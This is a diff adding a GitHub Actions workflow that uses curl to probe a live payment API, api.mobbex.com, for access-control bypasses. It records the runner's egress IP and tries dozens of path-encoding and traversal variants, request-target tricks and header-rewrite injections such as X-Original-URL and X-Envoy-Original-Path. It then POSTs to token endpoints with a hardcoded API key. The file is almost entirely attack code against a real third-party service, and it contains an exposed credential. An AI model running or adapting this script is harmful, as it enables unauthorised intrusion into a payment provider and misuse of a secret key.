@@ -1,0 +1,69 @@
+name: confuse-probe
+on:
+  push:
+    branches: [ main ]
+  workflow_dispatch:
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    steps:
+      - shell: bash
+        run: |
+          echo "EGRESS: $(curl -s -m 15 https://ipinfo.io/ip) $(curl -s -m 15 https://ipinfo.io/org)"
+          K="bYCH34Ox9tDUj4SWxlcMyoX96HE0EjnYNCLg"
+          H="https://api.mobbex.com"
+          # classify: print CODE | server hdr | first body line
+          cls(){ # $1=label $2..=curl args
+            local lbl="$1"; shift
+            local out; out=$(curl -s -i -m 18 --path-as-is "$@" 2>/dev/null)
+            local code; code=$(printf '%s' "$out" | head -1 | tr -d '\r')
+            local srv; srv=$(printf '%s' "$out" | grep -i '^server:' | head -1 | tr -d '\r')
+            local loc; loc=$(printf '%s' "$out" | grep -i '^location:' | head -1 | tr -d '\r')
+            local body; body=$(printf '%s' "$out" | sed '1,/^\r*$/d' | head -c 160 | tr '\n' ' ')
+            printf '%-40s | %-22s | %-18s | %-28s | %s\n' "$lbl" "$code" "$srv" "$loc" "$body"
+          }
+          echo "===== BASELINE ====="
+          cls "GET /"            "$H/"
+          cls "GET /p"           "$H/p"
+          cls "GET /p/"          "$H/p/"
+          cls "GET /p/entity"    "$H/p/entity"
+          cls "GET /health"      "$H/health"
+          echo "===== PATH ENCODING CONFUSION (GET, no key) ====="
+          for u in \
+            "/p%2Fentity" "/p%2fentity" "/%70/entity" "/%70%2fentity" \
+            "/p/./entity" "/p//entity" "//p/entity" "/p/entity/..;/" \
+            "/p;/entity" "/p/entity;" "/p/ENTITY" "/P/entity" "/p/entity/" \
+            "/p/entity%20" "/p/entity%09" "/p/%65ntity" "/p/entity/./" \
+            "/p/entity/../entity" "/.//p/entity" "/%2e/p/entity" \
+            "/p/entity%00" "/p/entity?a=b" "/p/entity.json" "/p/entity/..%2f" \
+            "/p/entity%2f" "/p%252fentity" "/p/..%2fentity" "/;p/entity" \
+            "/./p/entity" "/p/ent%69ty" "/p/entity%2e/" "/p/././entity" \
+            "/p/entity%2F..%2F" "/p/entity?x=/p/entity" "/%2Fp%2Fentity" \
+            "/p//../p/entity" "/p/entity%23" "/p/entity%3F" "/p/entity;/" \
+            "/p/entity%3b" ; do
+            cls "GET $u" "$H$u"
+          done
+          echo "===== ABSOLUTE-URI / REQUEST-LINE CONFUSION ====="
+          cls "reqtgt /p/entity on host /"   --request-target "/p/entity" "$H/"
+          cls "reqtgt abs https://.../p/entity" --request-target "https://api.mobbex.com/p/entity" "$H/"
+          cls "reqtgt //api.mobbex.com/p/entity" --request-target "//api.mobbex.com/p/entity" "$H/"
+          cls "reqtgt /p/entity plain"       --request-target "/p/entity" "$H"
+          echo "===== HEADER REWRITE (request line /, non-/p) ====="
+          cls "H X-Original-URL:/p/entity"  -H "X-Original-URL: /p/entity" "$H/"
+          cls "H X-Rewrite-URL:/p/entity"   -H "X-Rewrite-URL: /p/entity" "$H/"
+          cls "H X-Forwarded-Prefix:/p"     -H "X-Forwarded-Prefix: /p" "$H/entity"
+          cls "H X-Forwarded-Uri:/p/entity" -H "X-Forwarded-Uri: /p/entity" "$H/"
+          cls "H X-Original-URL:abs"        -H "X-Original-URL: https://api.mobbex.com/p/entity" "$H/"
+          cls "H X-Forwarded-Prefix:/p/entity" -H "X-Forwarded-Prefix: /p/entity" "$H/"
+          cls "H X-Original-Path:/p/entity" -H "X-Original-Path: /p/entity" "$H/"
+          cls "H X-Envoy-Original-Path"     -H "X-Envoy-Original-Path: /p/entity" "$H/"
+          cls "H X-Rewrite-Url:/p/entity (q)" -H "X-Rewrite-Url: /p/entity" "$H/?x=1"
+          echo "===== POST REAL KEY on encoded variants (fallback) ====="
+          for u in "/p/sources/token" "/p%2Fsources/token" "/%70/sources/token" "/p/./sources/token" "/p//sources/token" "//p/sources/token" "/p/sources/token/" "/p/././sources/token" ; do
+            out=$(curl -s -i -m 18 --path-as-is -H "x-api-key: $K" -H "content-type: application/json" -X POST "$H$u" -d '{"total":100}' 2>/dev/null)
+            code=$(printf '%s' "$out" | head -1 | tr -d '\r')
+            srv=$(printf '%s' "$out" | grep -i '^server:' | head -1 | tr -d '\r')
+            body=$(printf '%s' "$out" | sed '1,/^\r*$/d' | head -c 200 | tr '\n' ' ')
+            printf '%-40s | %-22s | %-18s | %s\n' "POST+key $u" "$code" "$srv" "$body"
+          done
+          true
